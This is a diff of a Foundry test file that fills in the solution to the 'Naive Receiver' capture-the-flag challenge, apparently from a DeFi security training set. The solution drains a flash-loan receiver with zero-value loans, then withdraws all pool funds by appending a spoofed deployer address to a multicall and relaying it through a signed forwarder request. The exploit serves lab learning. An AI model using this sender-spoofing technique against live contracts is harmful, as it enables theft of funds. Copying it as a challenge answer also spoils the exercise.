@@ -6,6 +6,7 @@ import {Test, console} from "forge-std/Test.sol";
 import {NaiveReceiverPool, Multicall, WETH} from "../../src/naive-receiver/NaiveReceiverPool.sol";
 import {FlashLoanReceiver} from "../../src/naive-receiver/FlashLoanReceiver.sol";
 import {BasicForwarder} from "../../src/naive-receiver/BasicForwarder.sol";
+import {AttackNaiveReceiver} from "../../src/naive-receiver/AttackNaiveReceiver.sol";
 
 contract NaiveReceiverChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -20,6 +21,7 @@ contract NaiveReceiverChallenge is Test {
     WETH weth;
     FlashLoanReceiver receiver;
     BasicForwarder forwarder;
+    AttackNaiveReceiver attacker;
 
     modifier checkSolvedByPlayer() {
         vm.startPrank(player, player);
@@ -46,6 +48,7 @@ contract NaiveReceiverChallenge is Test {
 
         // Deploy flashloan receiver contract and fund it with some initial WETH
         receiver = new FlashLoanReceiver(address(pool));
+        attacker = new AttackNaiveReceiver(payable(address(pool)));
         weth.deposit{value: WETH_IN_RECEIVER}();
         weth.transfer(address(receiver), WETH_IN_RECEIVER);
 
@@ -76,9 +79,51 @@ contract NaiveReceiverChallenge is Test {
     /**
      * CODE YOUR SOLUTION HERE
      */
-    function test_naiveReceiver() public checkSolvedByPlayer {
-        
-    }
+    
+function test_naiveReceiver() public checkSolvedByPlayer {
+    // Drain the receiver through zero-value flash loans
+    attacker.attack(address(receiver));
+
+    //Construct a malicious multicall payload
+    bytes[] memory calls = new bytes[](1);
+
+    bytes memory withdrawCall = abi.encodePacked(
+        abi.encodeCall(
+            pool.withdraw,
+            (WETH_IN_POOL + WETH_IN_RECEIVER, payable(recovery))
+        ),
+        bytes20(deployer)
+    );
+
+    calls[0] = withdrawCall;
+
+    //Construct the forwarder request
+    BasicForwarder.Request memory request = BasicForwarder.Request({
+        from: player,
+        target: address(pool),
+        value: 0,
+        gas: 1_000_000,
+        nonce: forwarder.nonces(player),
+        data: abi.encodeCall(pool.multicall, (calls)),
+        deadline: block.timestamp + 1 days
+    });
+
+    //Sign the EIP-712 request using the player's private key
+    bytes32 digest = keccak256(
+        abi.encodePacked(
+            "\x19\x01",
+            forwarder.domainSeparator(),
+            forwarder.getDataHash(request)
+        )
+    );
+
+    (uint8 v, bytes32 r, bytes32 s) = vm.sign(playerPk, digest);
+
+    bytes memory signature = abi.encodePacked(r, s, v);
+
+    //Execute the signed request
+    forwarder.execute(request, signature);
+}
 
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
